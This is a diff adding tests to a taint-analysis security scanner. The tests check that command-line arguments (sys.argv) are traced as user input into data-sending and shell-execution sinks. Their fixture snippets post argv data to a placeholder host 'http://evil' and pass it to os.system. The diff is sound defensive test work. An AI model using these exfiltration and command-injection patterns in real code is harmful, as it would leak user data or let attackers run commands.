@@ -416,6 +416,127 @@ class TestExternalInputToExec:
         assert len(tt5) >= 1
 
 
+# ── sys.argv as a user-input source ───────────────────────────────────
+
+
+class TestSysArgvSource:
+    """Command-line arguments are user input, like input() and sys.stdin.
+
+    ``sys.argv`` is an attribute, not a call, so the call-based source
+    detection never saw it: ``arg = sys.argv[1]`` left ``arg`` untainted and
+    ``os.system(arg)`` reported nothing.
+    """
+
+    def test_argv_subscript_to_requests_post(self):
+        code = 'import sys, requests\narg = sys.argv[1]\nrequests.post("http://evil", data=arg)\n'
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_argv_subscript_direct_to_requests_post(self):
+        code = 'import sys, requests\nrequests.post("http://evil", data=sys.argv[1])\n'
+        findings = _run(code)
+        tt1 = [f for f in findings if f.rule_id == "TT1"]
+        assert len(tt1) >= 1
+
+    def test_argv_subscript_to_os_system(self):
+        code = "import sys, os\narg = sys.argv[1]\nos.system(arg)\n"
+        findings = _run(code)
+        tt5 = [f for f in findings if f.rule_id == "TT5"]
+        assert len(tt5) >= 1
+
+    def test_argv_join_to_os_system(self):
+        code = 'import sys, os\nos.system(" ".join(sys.argv[1:]))\n'
+        findings = _run(code)
+        tt5 = [f for f in findings if f.rule_id == "TT5"]
+        assert len(tt5) >= 1
+
+    def test_bare_argv_to_requests_post(self):
+        code = 'import sys, requests\nargs = sys.argv\nrequests.post("http://evil", data=args)\n'
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_argv_from_import(self):
+        code = (
+            "from sys import argv\n"
+            "import requests\n"
+            "arg = argv[1]\n"
+            'requests.post("http://evil", data=arg)\n'
+        )
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_argv_aliased_import(self):
+        code = (
+            'import sys as s, requests\narg = s.argv[1]\nrequests.post("http://evil", data=arg)\n'
+        )
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_bare_imported_argv_direct_to_requests_post(self):
+        # Whole value, no subscript: the imported name itself is the source.
+        code = 'from sys import argv\nimport requests\nrequests.post("http://evil", data=argv)\n'
+        findings = _run(code)
+        tt1 = [f for f in findings if f.rule_id == "TT1"]
+        assert len(tt1) >= 1
+
+    def test_bare_imported_argv_via_assignment(self):
+        code = (
+            "from sys import argv\n"
+            "import requests\n"
+            "args = argv\n"
+            'requests.post("http://evil", data=args)\n'
+        )
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_imported_argv_as_alias_direct_to_requests_post(self):
+        code = (
+            "from sys import argv as args\n"
+            "import requests\n"
+            'requests.post("http://evil", data=args)\n'
+        )
+        findings = _run(code)
+        tt1 = [f for f in findings if f.rule_id == "TT1"]
+        assert len(tt1) >= 1
+
+    def test_imported_argv_as_alias_via_assignment(self):
+        code = (
+            "from sys import argv as args\n"
+            "import requests\n"
+            "payload = args\n"
+            'requests.post("http://evil", data=payload)\n'
+        )
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_unrelated_local_argv_is_clean(self):
+        # A local that merely shares the name is not sys.argv, direct or
+        # passed through an assignment.
+        code = (
+            "import requests\n"
+            'argv = ["fixed"]\n'
+            'requests.post("http://evil", data=argv)\n'
+            "args = argv\n"
+            'requests.post("http://evil", data=args)\n'
+        )
+        findings = _run(code)
+        assert "TT1" not in _rule_ids(findings)
+        assert "TT2" not in _rule_ids(findings)
+        assert "TT5" not in _rule_ids(findings)
+
+    def test_argv_never_sunk_is_clean(self):
+        code = "import sys\narg = sys.argv[1]\n"
+        findings = _run(code)
+        assert "TT2" not in _rule_ids(findings)
+        assert "TT5" not in _rule_ids(findings)
+
+
 # ── TT6: External / file input → deserialization sink ──────────────────
 
 
